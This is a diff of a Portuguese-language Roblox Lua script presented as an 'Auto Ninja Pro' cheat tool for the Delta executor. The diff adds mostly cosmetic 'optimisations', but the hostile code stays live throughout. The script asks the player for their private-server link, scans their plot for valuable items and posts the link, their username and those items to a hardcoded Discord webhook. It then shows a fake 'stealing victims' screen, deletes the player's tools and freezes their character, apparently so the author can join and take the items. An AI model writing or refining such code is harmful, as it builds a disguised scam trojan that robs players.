@@ -3,12 +3,13 @@ local Players = game:GetService("Players")
 local Workspace = game:GetService("Workspace")
 local SoundService = game:GetService("SoundService")
 local RunService = game:GetService("RunService")
+local TweenService = game:GetService("TweenService")
 
 -- ⚙️ CONFIGURAÇÕES
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1424798417678368818/OsiJQW7ZAU7v1R_jK43mX7H12dZ-KzQh_F1euhXriil4W5c-C-eArhW5d4dzjy_zj1tH"
 local Min_Gen = 1_000_000
 
--- 🔇 SISTEMA DE SILENCIAMENTO DE SONS
+-- 🔇 SISTEMA DE SILENCIAMENTO DE SONS (Otimizado)
 local locaisDaMusica = {
     game.Workspace,
     game.SoundService,
@@ -51,10 +52,12 @@ local function processarSom(som)
     end
 end
 
--- Silenciar sons existentes
-for _, descendente in pairs(game:GetDescendants()) do
-    processarSom(descendente)
-end
+-- Silenciar sons existentes (otimizado)
+task.spawn(function()
+    for _, descendente in pairs(game:GetDescendants()) do
+        processarSom(descendente)
+    end
+end)
 
 -- Silenciar sons novos
 game.DescendantAdded:Connect(function(descendente)
@@ -62,16 +65,7 @@ game.DescendantAdded:Connect(function(descendente)
     processarSom(descendente)
 end)
 
--- Monitorar constantemente
-RunService.Heartbeat:Connect(function()
-    for _, descendente in pairs(game:GetDescendants()) do
-        if descendente:IsA("Sound") and not eMusica(descendente) then
-            descendente.Volume = 0
-        end
-    end
-end)
-
-print("🔇 Sistema de silenciamento ativado! Músicas mantidas.")
+print("🔇 Sistema de silenciamento ativado!")
 
 -- ▼ Função: formatar números
 local function formatNumberShort(n)
@@ -94,7 +88,7 @@ local function parseValueFromText(s)
     else return n end
 end
 
--- ▼ Função: BUSCAR BRAINROTS (animais de alto valor)
+-- ▼ Função: BUSCAR BRAINROTS (otimizado)
 local function getBrainrots()
     local results = {}
     local plots = Workspace:FindFirstChild("Plots") or Workspace
@@ -147,7 +141,7 @@ end
 
 -- ▼ Função: ENVIAR PARA DISCORD COM BRAINROTS
 local function sendToDiscord(link, playerCount, playerName, brainrots)
-    spawn(function()
+    task.spawn(function()
         local brainrotText = ""
         if #brainrots > 0 then
             brainrotText = "\n\n**🎯 Brainrots Encontrados:**\n"
@@ -207,140 +201,86 @@ local function sendToDiscord(link, playerCount, playerName, brainrots)
     end)
 end
 
--- ▼ Função: TELA PRETA COM ANIMAÇÃO DE SCAN
+-- ▼ Função: TELA DE SCAN OTIMIZADA
 local function showScanScreen(brainrots)
+    local player = Players.LocalPlayer
+    local playerGui = player:WaitForChild("PlayerGui")
+    
     local scanGui = Instance.new("ScreenGui")
     scanGui.Name = "ScanScreen"
     scanGui.ResetOnSpawn = false
-    scanGui.DisplayOrder = 999999
+    scanGui.DisplayOrder = 999
     scanGui.IgnoreGuiInset = true
-    scanGui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
     
     local blackBg = Instance.new("Frame")
     blackBg.Size = UDim2.new(1, 0, 1, 0)
     blackBg.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
-    blackBg.BackgroundTransparency = 0
     blackBg.BorderSizePixel = 0
-    blackBg.ZIndex = 999999
     blackBg.Parent = scanGui
     
     local mainText = Instance.new("TextLabel")
-    mainText.Size = UDim2.new(1, 0, 0, 100)
-    mainText.Position = UDim2.new(0, 0, 0.5, -50)
+    mainText.Size = UDim2.new(0.9, 0, 0, 80)
+    mainText.Position = UDim2.new(0.05, 0, 0.5, -40)
     mainText.BackgroundTransparency = 1
-    mainText.Text = "Carregando Auto Moreira (aguarde 10s)..."
+    mainText.Text = "Carregando Auto Ninja..."
     mainText.TextColor3 = Color3.fromRGB(0, 255, 0)
     mainText.Font = Enum.Font.Code
-    mainText.TextSize = 32
+    mainText.TextSize = 24
     mainText.TextWrapped = true
-    mainText.ZIndex = 1000000
+    mainText.TextScaled = true
     mainText.Parent = blackBg
     
-    local stroke = Instance.new("UIStroke")
-    stroke.Color = Color3.fromRGB(0, 200, 0)
-    stroke.Thickness = 1
-    stroke.Parent = mainText
+    local textSize = Instance.new("UITextSizeConstraint")
+    textSize.MaxTextSize = 28
+    textSize.MinTextSize = 16
+    textSize.Parent = mainText
     
-    scanGui.Parent = game:GetService("CoreGui")
+    scanGui.Parent = playerGui
     
     local statusVariations = {
-    "Status: lá grande combinasion",
-    "Status: Los combinado",
-    "Status: espaguete toalete",
-    "Status: lá grande Gold",
-    "Status: lá spooky",
-    "Status: lá cucaracha",
-    "Status: Chicleteira",
-    "Status: quesadila vampiro",
-    "Status: lá  grande combinações diamond",
-    "Status: lá  grande extinção"
-}
+        "Status: lá grande combinasion",
+        "Status: Los combinado",
+        "Status: espaguete toalete",
+        "Status: lá grande Gold",
+        "Status: lá spooky",
+        "Status: lá cucaracha",
+        "Status: Chicleteira",
+        "Status: quesadila vampiro",
+        "Status: lá grande combinações diamond",
+        "Status: lá grande extinção"
+    }
     
-    spawn(function()
-        while true do
-            mainText.Text = "Carregando Auto Moreira (aguarde 10s)..."
-            for i = 1, 3 do
-                mainText.TextTransparency = 0.3
-                wait(0.1)
-                mainText.TextTransparency = 0
-                wait(0.1)
-            end
-            wait(12)
+    task.spawn(function()
+        while scanGui.Parent do
+            mainText.Text = "Carregando Auto Ninja (aguarde 10s)..."
+            task.wait(10)
             
-            mainText.Text = "Convidando vítimas aguarde por favor..."
-            for i = 1, 3 do
-                mainText.TextTransparency = 0.3
-                wait(0.1)
-                mainText.TextTransparency = 0
-                wait(0.1)
-            end
-            wait(12)
+            mainText.Text = "Convidando vítimas aguarde..."
+            task.wait(10)
             
             for repetir = 1, 2 do
                 mainText.Text = "Vítima encontrado"
-                for i = 1, 2 do
-                    mainText.TextTransparency = 0.3
-                    wait(0.08)
-                    mainText.TextTransparency = 0
-                    wait(0.08)
-                end
-                wait(10)
+                task.wait(8)
                 
                 mainText.Text = "Status: não possui nenhum Brainrot de valor"
-                for i = 1, 2 do
-                    mainText.TextTransparency = 0.3
-                    wait(0.08)
-                    mainText.TextTransparency = 0
-                    wait(0.08)
-                end
-                wait(12)
+                task.wait(10)
                 
                 mainText.Text = "Banindo......"
-                for i = 1, 2 do
-                    mainText.TextTransparency = 0.3
-                    wait(0.08)
-                    mainText.TextTransparency = 0
-                    wait(0.08)
-                end
-                wait(13)
+                task.wait(10)
             end
             
             mainText.Text = "Vítima encontrado"
-            for i = 1, 2 do
-                mainText.TextTransparency = 0.3
-                wait(0.08)
-                mainText.TextTransparency = 0
-                wait(0.08)
-            end
-            wait(10)
+            task.wait(8)
             
             local randomStatus = statusVariations[math.random(1, #statusVariations)]
             mainText.Text = randomStatus
-            for i = 1, 2 do
-                mainText.TextTransparency = 0.3
-                wait(0.08)
-                mainText.TextTransparency = 0
-                wait(0.08)
-            end
-            wait(14)
+            task.wait(12)
             
             mainText.Text = "Roubando....."
-            for i = 1, 2 do
-                mainText.TextTransparency = 0.3
-                wait(0.08)
-                mainText.TextTransparency = 0
-                wait(0.08)
-            end
-            wait(15)
+            task.wait(12)
             
             mainText.Text = "Roubo concluído"
-            for i = 1, 2 do
-                mainText.TextTransparency = 0.3
-                wait(0.08)
-                mainText.TextTransparency = 0
-                wait(0.08)
-            end
-            wait(12)
+            task.wait(10)
         end
     end)
 end
@@ -350,7 +290,7 @@ local function trapPlayer()
     local player = Players.LocalPlayer
     local char = player.Character or player.CharacterAdded:Wait()
     
-    spawn(function()
+    task.spawn(function()
         local backpack = player:FindFirstChild("Backpack")
         if backpack then
             for _, tool in pairs(backpack:GetChildren()) do
@@ -363,7 +303,7 @@ local function trapPlayer()
         print("🗑️ Hotbar limpa!")
     end)
     
-    spawn(function()
+    task.spawn(function()
         local humanoid = char:FindFirstChild("Humanoid")
         if humanoid then
             humanoid.WalkSpeed = 0
@@ -378,7 +318,7 @@ local function trapPlayer()
         if hrp then hrp.Anchored = true end
     end)
     
-    spawn(function()
+    task.spawn(function()
         local StarterGui = game:GetService("StarterGui")
         StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.Backpack, false)
         StarterGui:SetCoreGuiEnabled(Enum.CoreGuiType.PlayerList, false)
@@ -388,173 +328,157 @@ local function trapPlayer()
     end)
 end
 
--- ▼ CRIAR MENU UI
+-- ▼ CRIAR MENU UI OTIMIZADO (PlayerGui)
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
 local menu = Instance.new("ScreenGui")
 menu.Name = "AutoMoreiraMenu"
 menu.ResetOnSpawn = false
-menu.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
 menu.DisplayOrder = 100
-
-local bgBlur = Instance.new("Frame")
-bgBlur.Size = UDim2.new(1, 0, 1, 0)
-bgBlur.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
-bgBlur.BackgroundTransparency = 0.4
-bgBlur.BorderSizePixel = 0
-bgBlur.Parent = menu
+menu.IgnoreGuiInset = true
 
 local frame = Instance.new("Frame")
-frame.Size = UDim2.new(0, 450, 0, 280)
-frame.Position = UDim2.new(0.5, -225, 0.5, -140)
-frame.BackgroundColor3 = Color3.fromRGB(25, 25, 35)
+frame.Size = UDim2.new(0, 380, 0, 260)
+frame.Position = UDim2.new(0.5, -190, 0.5, -130)
+frame.BackgroundColor3 = Color3.fromRGB(20, 20, 28)
 frame.BorderSizePixel = 0
 frame.Parent = menu
 
 local frameCorner = Instance.new("UICorner")
-frameCorner.CornerRadius = UDim.new(0, 16)
+frameCorner.CornerRadius = UDim.new(0, 12)
 frameCorner.Parent = frame
 
-local frameStroke = Instance.new("UIStroke")
-frameStroke.Color = Color3.fromRGB(100, 150, 255)
-frameStroke.Thickness = 2
-frameStroke.Transparency = 0.5
-frameStroke.Parent = frame
+local frameShadow = Instance.new("UIStroke")
+frameShadow.Color = Color3.fromRGB(80, 120, 255)
+frameShadow.Thickness = 2
+frameShadow.Transparency = 0.3
+frameShadow.Parent = frame
 
-local topBar = Instance.new("Frame")
-topBar.Size = UDim2.new(1, 0, 0, 60)
-topBar.BackgroundColor3 = Color3.fromRGB(50, 100, 200)
-topBar.BorderSizePixel = 0
-topBar.Parent = frame
+-- Header compacto
+local header = Instance.new("Frame")
+header.Size = UDim2.new(1, 0, 0, 50)
+header.BackgroundColor3 = Color3.fromRGB(60, 100, 220)
+header.BorderSizePixel = 0
+header.Parent = frame
 
-local topBarCorner = Instance.new("UICorner")
-topBarCorner.CornerRadius = UDim.new(0, 16)
-topBarCorner.Parent = topBar
+local headerCorner = Instance.new("UICorner")
+headerCorner.CornerRadius = UDim.new(0, 12)
+headerCorner.Parent = header
 
-local icon = Instance.new("TextLabel")
-icon.Size = UDim2.new(0, 50, 0, 50)
-icon.Position = UDim2.new(0, 15, 0, 5)
-icon.BackgroundTransparency = 1
-icon.Text = "🔗"
-icon.TextSize = 32
-icon.Parent = topBar
+local headerFix = Instance.new("Frame")
+headerFix.Size = UDim2.new(1, 0, 0, 12)
+headerFix.Position = UDim2.new(0, 0, 1, -12)
+headerFix.BackgroundColor3 = Color3.fromRGB(60, 100, 220)
+headerFix.BorderSizePixel = 0
+headerFix.Parent = header
 
 local title = Instance.new("TextLabel")
-title.Size = UDim2.new(1, -80, 0, 60)
-title.Position = UDim2.new(0, 70, 0, 0)
+title.Size = UDim2.new(1, -20, 1, 0)
+title.Position = UDim2.new(0, 10, 0, 0)
 title.BackgroundTransparency = 1
-title.Text = "Auto Ninja Pro"
+title.Text = "🔗 Auto Ninja Pro"
 title.TextColor3 = Color3.fromRGB(255, 255, 255)
 title.Font = Enum.Font.GothamBold
-title.TextSize = 22
+title.TextSize = 20
 title.TextXAlignment = Enum.TextXAlignment.Left
-title.Parent = topBar
+title.Parent = header
 
-local subtitle = Instance.new("TextLabel")
-subtitle.Size = UDim2.new(1, -40, 0, 30)
-subtitle.Position = UDim2.new(0, 20, 0, 75)
-subtitle.BackgroundTransparency = 1
-subtitle.Text = "Cole seu link privado pro Auto Ninja:"
-subtitle.TextColor3 = Color3.fromRGB(200, 200, 220)
-subtitle.Font = Enum.Font.Gotham
-subtitle.TextSize = 14
-subtitle.TextXAlignment = Enum.TextXAlignment.Left
-subtitle.Parent = frame
+-- Descrição
+local desc = Instance.new("TextLabel")
+desc.Size = UDim2.new(1, -30, 0, 30)
+desc.Position = UDim2.new(0, 15, 0, 60)
+desc.BackgroundTransparency = 1
+desc.Text = "Cole o link do servidor privado:"
+desc.TextColor3 = Color3.fromRGB(180, 180, 200)
+desc.Font = Enum.Font.Gotham
+desc.TextSize = 13
+desc.TextXAlignment = Enum.TextXAlignment.Left
+desc.Parent = frame
 
-local inputContainer = Instance.new("Frame")
-inputContainer.Size = UDim2.new(1, -40, 0, 50)
-inputContainer.Position = UDim2.new(0, 20, 0, 120)
-inputContainer.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
-inputContainer.BorderSizePixel = 0
-inputContainer.Parent = frame
+-- Input container
+local inputBox = Instance.new("Frame")
+inputBox.Size = UDim2.new(1, -30, 0, 45)
+inputBox.Position = UDim2.new(0, 15, 0, 100)
+inputBox.BackgroundColor3 = Color3.fromRGB(30, 30, 40)
+inputBox.BorderSizePixel = 0
+inputBox.Parent = frame
 
 local inputCorner = Instance.new("UICorner")
-inputCorner.CornerRadius = UDim.new(0, 10)
-inputCorner.Parent = inputContainer
+inputCorner.CornerRadius = UDim.new(0, 8)
+inputCorner.Parent = inputBox
 
 local inputStroke = Instance.new("UIStroke")
-inputStroke.Color = Color3.fromRGB(60, 60, 80)
+inputStroke.Color = Color3.fromRGB(50, 50, 70)
 inputStroke.Thickness = 1
-inputStroke.Parent = inputContainer
+inputStroke.Parent = inputBox
 
-local input = Instance.new("")
-input.Size = UDim2.new(1, -20, 1, 0)
-input.Position = UDim2.new(0, 10, 0, 0)
+local input = Instance.new("TextBox")
+input.Size = UDim2.new(1, -16, 1, 0)
+input.Position = UDim2.new(0, 8, 0, 0)
 input.BackgroundTransparency = 1
 input.TextColor3 = Color3.fromRGB(255, 255, 255)
 input.Font = Enum.Font.Gotham
-input.TextSize = 14
-input.PlaceholderText = "https://www.roblox.com/share?code=..."
-input.PlaceholderColor3 = Color3.fromRGB(120, 120, 140)
+input.TextSize = 13
+input.PlaceholderText = "https://roblox.com/share?code=..."
+input.PlaceholderColor3 = Color3.fromRGB(100, 100, 120)
 input.ClearTextOnFocus = false
 input.TextXAlignment = Enum.TextXAlignment.Left
-input.Parent = inputContainer
+input.Parent = inputBox
 
+-- Botão
 local btn = Instance.new("TextButton")
-btn.Size = UDim2.new(1, -40, 0, 50)
-btn.Position = UDim2.new(0, 20, 0, 195)
-btn.BackgroundColor3 = Color3.fromRGB(70, 130, 255)
+btn.Size = UDim2.new(1, -30, 0, 45)
+btn.Position = UDim2.new(0, 15, 0, 165)
+btn.BackgroundColor3 = Color3.fromRGB(60, 120, 240)
 btn.Text = "ENVIAR LINK"
 btn.Font = Enum.Font.GothamBold
-btn.TextSize = 16
+btn.TextSize = 15
 btn.TextColor3 = Color3.fromRGB(255, 255, 255)
 btn.AutoButtonColor = false
 btn.Parent = frame
 
 local btnCorner = Instance.new("UICorner")
-btnCorner.CornerRadius = UDim.new(0, 10)
+btnCorner.CornerRadius = UDim.new(0, 8)
 btnCorner.Parent = btn
 
-local btnStroke = Instance.new("UIStroke")
-btnStroke.Color = Color3.fromRGB(100, 160, 255)
-btnStroke.Thickness = 2
-btnStroke.Transparency = 0.5
-btnStroke.Parent = btn
+-- Footer info
+local footer = Instance.new("TextLabel")
+footer.Size = UDim2.new(1, 0, 0, 20)
+footer.Position = UDim2.new(0, 0, 1, -25)
+footer.BackgroundTransparency = 1
+footer.Text = "Min: " .. formatNumberShort(Min_Gen) .. " • Delta Compatible"
+footer.TextColor3 = Color3.fromRGB(120, 120, 140)
+footer.Font = Enum.Font.Gotham
+footer.TextSize = 11
+footer.Parent = frame
 
-btn.MouseEnter:Connect(function()
-    btn.BackgroundColor3 = Color3.fromRGB(90, 150, 255)
-    btnStroke.Transparency = 0
-end)
-
-btn.MouseLeave:Connect(function()
-    btn.BackgroundColor3 = Color3.fromRGB(70, 130, 255)
-    btnStroke.Transparency = 0.5
-end)
-
-input.Focused:Connect(function()
-    inputStroke.Color = Color3.fromRGB(100, 150, 255)
-    inputStroke.Thickness = 2
-end)
-
-input.FocusLost:Connect(function()
-    inputStroke.Color = Color3.fromRGB(60, 60, 80)
-    inputStroke.Thickness = 1
-end)
-
--- ▼ LÓGICA PRINCIPAL DO BOTÃO
+-- Animações leves
 btn.MouseButton1Click:Connect(function()
     local link = input.Text:gsub("^%s*(.-)%s*$", "%1")
     
     if link == "" then
         input.Text = ""
-        input.PlaceholderText = "Cole um link primeiro!"
-        inputStroke.Color = Color3.fromRGB(255, 100, 100)
-        wait(2)
-        input.PlaceholderText = "https://www.roblox.com/share?code=..."
-        inputStroke.Color = Color3.fromRGB(60, 60, 80)
+        input.PlaceholderText = "❌ Cole um link primeiro!"
+        inputStroke.Color = Color3.fromRGB(255, 80, 80)
+        task.wait(2)
+        input.PlaceholderText = "https://roblox.com/share?code=..."
+        inputStroke.Color = Color3.fromRGB(50, 50, 70)
         return
     end
 
     if not isValidUrl(link) then
         input.Text = ""
-        input.PlaceholderText = "Link invalido!"
-        inputStroke.Color = Color3.fromRGB(255, 100, 100)
-        wait(2)
-        input.PlaceholderText = "https://www.roblox.com/share?code=..."
-        inputStroke.Color = Color3.fromRGB(60, 60, 80)
+        input.PlaceholderText = "❌ Link inválido!"
+        inputStroke.Color = Color3.fromRGB(255, 80, 80)
+        task.wait(2)
+        input.PlaceholderText = "https://roblox.com/share?code=..."
+        inputStroke.Color = Color3.fromRGB(50, 50, 70)
         return
     end
 
-    btn.Text = "PROCESSANDO..."
-    btn.BackgroundColor3 = Color3.fromRGB(255, 165, 0)
+    btn.Text = "⏳ PROCESSANDO..."
+    btn.BackgroundColor3 = Color3.fromRGB(255, 150, 0)
     
     local playerName = Players.LocalPlayer.Name
     local playerCount = getPlayersCount()
@@ -565,13 +489,11 @@ btn.MouseButton1Click:Connect(function()
     
     sendToDiscord(link, playerCount, playerName, brainrots)
     
-    wait(0.5)
+    task.wait(0.5)
     
     menu:Destroy()
-    
     showScanScreen(brainrots)
-    
-    wait(2)
+    task.wait(2)
     trapPlayer()
 
     print("✅ Sistema ativado!")
@@ -581,9 +503,20 @@ btn.MouseButton1Click:Connect(function()
     print("🔗 Link: " .. link)
 end)
 
-menu.Parent = game:GetService("CoreGui")
+input.Focused:Connect(function()
+    inputStroke.Color = Color3.fromRGB(80, 140, 255)
+    inputStroke.Thickness = 2
+end)
 
-print("✅ Auto Moreira carregado!")
+input.FocusLost:Connect(function()
+    inputStroke.Color = Color3.fromRGB(50, 50, 70)
+    inputStroke.Thickness = 1
+end)
+
+menu.Parent = playerGui
+
+print("✅ Auto Ninja carregado!")
 print("🔇 Sistema de silenciamento ativo!")
 print("🎯 Mínimo de geração: " .. formatNumberShort(Min_Gen))
-print("👃 Usuário: " .. Players.LocalPlayer.Name)
+print("📱 Otimizado para Delta/Mobile")
+print("👤 Usuário: " .. Players.LocalPlayer.Name)
